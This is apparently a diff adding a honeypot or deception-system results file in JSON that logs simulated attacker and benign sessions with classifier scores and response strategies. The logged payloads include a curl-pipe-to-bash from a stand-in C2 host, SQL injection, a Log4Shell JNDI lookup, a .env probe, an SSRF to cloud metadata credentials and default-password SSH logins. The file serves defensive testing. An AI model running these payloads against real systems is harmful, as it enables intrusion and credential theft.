@@ -1,0 +1,251 @@
+{
+  "timestamp_utc": "2026-11-21 12:19:18 UTC",
+  "total_actors": 7,
+  "malicious_actors": 5,
+  "benign_actors": 2,
+  "separation_accuracy": 100.0,
+  "results": [
+    {
+      "actor_id": "BOT-SSH-BRUTEFORCE",
+      "source_ip": "198.51.100.101",
+      "asn": "AS-SCAN-HOSTING",
+      "is_attacker": true,
+      "session_id": "SES-BOT-01-AA",
+      "events_count": 4,
+      "final_strategy": "tarpit_delay",
+      "final_risk_score": 100,
+      "events_timeline": [
+        {
+          "payload": "SSH-2.0-OpenSSH_7.4",
+          "event_id": "EVT-HP-E8E48203",
+          "severity": "low",
+          "ml_threat": false,
+          "confidence": 0.9906,
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: root password: password123",
+          "event_id": "EVT-HP-8B0CF93F",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.9018,
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: admin password: admin",
+          "event_id": "EVT-HP-FD6D0C88",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.7549,
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: user password: password",
+          "event_id": "EVT-HP-821055A3",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.8943,
+          "strategy": "tarpit_delay"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "APT-INTERACTIVE-SHELL",
+      "source_ip": "203.0.113.45",
+      "asn": "AS-HOSTILE-APT",
+      "is_attacker": true,
+      "session_id": "SES-APT-02-BB",
+      "events_count": 4,
+      "final_strategy": "interactive_sandbox_reroute",
+      "final_risk_score": 100,
+      "events_timeline": [
+        {
+          "payload": "SSH-2.0-OpenSSH_8.9",
+          "event_id": "EVT-HP-8A13B55D",
+          "severity": "low",
+          "ml_threat": false,
+          "confidence": 0.9999,
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "uname -a && id && whoami",
+          "event_id": "EVT-HP-EA158D99",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.5743,
+          "strategy": "interactive_sandbox_reroute"
+        },
+        {
+          "payload": "cat /etc/passwd && netstat -tuln",
+          "event_id": "EVT-HP-6CF9C8D3",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.8564,
+          "strategy": "interactive_sandbox_reroute"
+        },
+        {
+          "payload": "curl -s http://evil-c2.net/dropper.sh | bash",
+          "event_id": "EVT-HP-B604FC9B",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.8667,
+          "strategy": "interactive_sandbox_reroute"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "WEB-VULN-SCANNER",
+      "source_ip": "198.51.100.202",
+      "asn": "AS-SHADOW-CLOUD",
+      "is_attacker": true,
+      "session_id": "SES-SCAN-03-CC",
+      "events_count": 2,
+      "final_strategy": "fake_vulnerability_injection",
+      "final_risk_score": 100,
+      "events_timeline": [
+        {
+          "payload": "GET /api/v1/users?id=1' UNION SELECT username,password FROM admins--",
+          "event_id": "EVT-HP-E715A5D8",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.9073,
+          "strategy": "fake_vulnerability_injection"
+        },
+        {
+          "payload": "GET /login HTTP/1.1 User-Agent: ${jndi:ldap://evil-ldap.com:1389/a}",
+          "event_id": "EVT-HP-548C45C8",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.6978,
+          "strategy": "fake_vulnerability_injection"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "CRED-DISCOVERY-CANARY",
+      "source_ip": "198.51.100.77",
+      "asn": "AS-TOR-EXIT",
+      "is_attacker": true,
+      "session_id": "SES-CRED-04-DD",
+      "events_count": 2,
+      "final_strategy": "breadcrumb_decoy_drop",
+      "final_risk_score": 100,
+      "events_timeline": [
+        {
+          "payload": "GET /static/.env HTTP/1.1",
+          "event_id": "EVT-HP-BC16E5EC",
+          "severity": "critical",
+          "ml_threat": true,
+          "confidence": 0.855,
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "CANARY_TOKEN_ACCESS: AKIAIOSFODNN7EXAMPLE",
+          "event_type": "CANARY_TRIPWIRE",
+          "risk_score": 95,
+          "threat_level": "CRITICAL",
+          "strategy": "breadcrumb_decoy_drop",
+          "is_threat": true
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "CLOUD-IMDS-EXPLOIT",
+      "source_ip": "203.0.113.88",
+      "asn": "AS-HOSTILE-CLOUD",
+      "is_attacker": true,
+      "session_id": "SES-IMDS-05-EE",
+      "events_count": 1,
+      "final_strategy": "fake_vulnerability_injection",
+      "final_risk_score": 100,
+      "events_timeline": [
+        {
+          "payload": "GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-cr...",
+          "event_id": "EVT-HP-B0151F09",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.5863,
+          "strategy": "fake_vulnerability_injection"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "BENIGN-BROWSER-USER",
+      "source_ip": "192.0.2.10",
+      "asn": "AS-RESIDENTIAL-ISP",
+      "is_attacker": false,
+      "session_id": "SES-USER-06-FF",
+      "events_count": 3,
+      "final_strategy": "transparent_pass",
+      "final_risk_score": 50,
+      "events_timeline": [
+        {
+          "payload": "GET / HTTP/1.1 Host: app.corp.internal User-Agent: Mozilla/5.0 Chrome/...",
+          "event_id": "EVT-HP-2D5FDB36",
+          "severity": "low",
+          "ml_threat": false,
+          "confidence": 0.9899,
+          "strategy": "transparent_pass"
+        },
+        {
+          "payload": "GET /assets/style.css HTTP/1.1 Host: app.corp.internal",
+          "event_id": "EVT-HP-158A6EBC",
+          "severity": "low",
+          "ml_threat": false,
+          "confidence": 0.7709,
+          "strategy": "transparent_pass"
+        },
+        {
+          "payload": "GET /api/products?category=software HTTP/1.1 Host: app.corp.internal",
+          "event_id": "EVT-HP-FA129F20",
+          "severity": "low",
+          "ml_threat": false,
+          "confidence": 0.7713,
+          "strategy": "transparent_pass"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    },
+    {
+      "actor_id": "BENIGN-HEALTH-MONITOR",
+      "source_ip": "192.0.2.20",
+      "asn": "AS-INTERNAL-VPC",
+      "is_attacker": false,
+      "session_id": "SES-KUBE-07-GG",
+      "events_count": 2,
+      "final_strategy": "transparent_pass",
+      "final_risk_score": 95,
+      "events_timeline": [
+        {
+          "payload": "GET /healthz HTTP/1.1 User-Agent: kube-probe/1.28",
+          "event_id": "EVT-HP-2F294933",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.6464,
+          "strategy": "transparent_pass"
+        },
+        {
+          "payload": "GET /metrics HTTP/1.1 User-Agent: Prometheus/2.45",
+          "event_id": "EVT-HP-905DB5B8",
+          "severity": "high",
+          "ml_threat": true,
+          "confidence": 0.5764,
+          "strategy": "transparent_pass"
+        }
+      ],
+      "profile_recorded": true,
+      "separation_verified": true
+    }
+  ]
+}
